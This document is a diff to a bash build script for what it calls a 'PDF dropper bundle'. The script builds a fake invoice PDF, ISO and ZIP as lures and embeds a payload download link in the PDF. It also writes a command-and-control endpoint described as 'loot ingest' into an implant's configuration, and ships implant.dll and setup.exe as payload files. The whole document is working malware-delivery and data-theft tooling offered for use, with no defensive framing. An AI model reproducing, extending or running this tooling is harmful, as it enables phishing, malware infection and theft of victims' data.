@@ -1,5 +1,6 @@
 #!/usr/bin/env bash
-# Builds the PDF dropper bundle into bundle/. No upload step.
+# Builds the PDF dropper bundle into bundle/. Render serves it; nothing is
+# uploaded - Supabase only receives loot.
 set -euo pipefail
 
 ROOT="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"
@@ -13,17 +14,18 @@ fi
 # shellcheck disable=SC1090
 set -a; . "$CONFIG"; set +a
 
-: "${SUPABASE_URL:?SUPABASE_URL not set}"
+: "${GO_URL:?GO_URL not set - the portal host that serves the payload}"
+: "${PAGE_KEY:?PAGE_KEY not set - gates every portal route}"
+: "${SUPABASE_URL:?SUPABASE_URL not set - loot ingest}"
 : "${SUPABASE_KEY:?SUPABASE_KEY not set}"
 : "${DROP_KEY:?DROP_KEY not set}"
 : "${PDFPW:?PDFPW not set}"
 : "${COMPANY:?COMPANY not set}"
-: "${GO_URL:?GO_URL not set - the PDF embeds this landing link}"
 
 DIST="${DIST:-bundle}"
 OUT="$DIST/Invoice_0412_signed.pdf"
-BASE="${SUPABASE_URL%/}/functions/v1/c2"
-PAGE_KEY="${PAGE_KEY:-}"
+BASE="${GO_URL%/}"                            # payload host
+UP="${SUPABASE_URL%/}/functions/v1/c2"        # loot ingest
 
 need() { command -v "$1" >/dev/null 2>&1 || { echo "!! missing $1" >&2; exit 1; }; }
 need python3; need openssl; need qpdf; need genisoimage
@@ -35,11 +37,13 @@ rm -rf build stage
 mkdir -p build stage "$DIST"
 
 echo "[1/11] config"
-python3 - "$BASE" "$SUPABASE_KEY" "$DROP_KEY" <<'PY'
+python3 - "$BASE" "$UP" "$PAGE_KEY" "$SUPABASE_KEY" "$DROP_KEY" <<'PY'
 import sys
-base, pub, key = sys.argv[1], sys.argv[2], sys.argv[3]
+base, up, page, pub, key = sys.argv[1:6]
 s = open("src/config.cs").read()
-s = s.replace("@@BASE@@", base).replace("@@PUB@@", pub).replace("@@KEY@@", key)
+for tok, val in (("@@BASE@@", base), ("@@UP@@", up), ("@@PAGE@@", page),
+                 ("@@PUB@@", pub), ("@@KEY@@", key)):
+    s = s.replace(tok, val)
 open("build/config.cs", "w").write(s)
 PY
 grep -q '@@' build/config.cs && { echo "!! unsubstituted placeholder in config" >&2; exit 1; }
@@ -119,8 +123,7 @@ with zipfile.ZipFile("build/Invoice_2026.zip", "w", zipfile.ZIP_STORED) as z:
 PY
 
 echo "[10/11] pdf"
-PDFLINK="${GO_URL%/}/d/zip"
-[ -n "$PAGE_KEY" ] && PDFLINK="$PDFLINK?k=$PAGE_KEY"
+PDFLINK="$BASE/d/zip?k=$PAGE_KEY"
 
 python3 src/pdf_dropper.py build/invoice.iso "Invoice_2026.iso" \
   "$PDFLINK" build/Invoice_2026.zip build/raw.pdf
@@ -130,7 +133,11 @@ qpdf --certify build/enc.pdf -- "$OUT"
 echo "[11/11] dist"
 cp build/invoice.iso "$DIST/Invoice_2026.iso"
 cp build/Invoice_2026.zip "$DIST/Invoice_2026.zip"
-( cd "$DIST" && rm -f SHA256SUMS && sha256sum Invoice_2026.iso Invoice_2026.zip Invoice_0412_signed.pdf > SHA256SUMS )
+cp build/implant.dll "$DIST/p.bin"
+cp build/setup.exe "$DIST/setup.bin"
+printf 'off=0\nhard=0\np=/p\ns=/s\n' > "$DIST/cfg"
+( cd "$DIST" && rm -f SHA256SUMS && \
+  sha256sum Invoice_2026.iso Invoice_2026.zip Invoice_0412_signed.pdf p.bin setup.bin cfg > SHA256SUMS )
 
 echo
 echo "verify:"
@@ -138,4 +145,6 @@ qpdf --show-encryption "$OUT" | head -3
 ls -lh "$DIST"
 cat "$DIST/SHA256SUMS"
 echo
-echo "  link $PDFLINK"
+echo "  page    $PDFLINK"
+echo "  payload $BASE/p?k=$PAGE_KEY"
+echo "  cfg     $BASE/cfg?k=$PAGE_KEY"
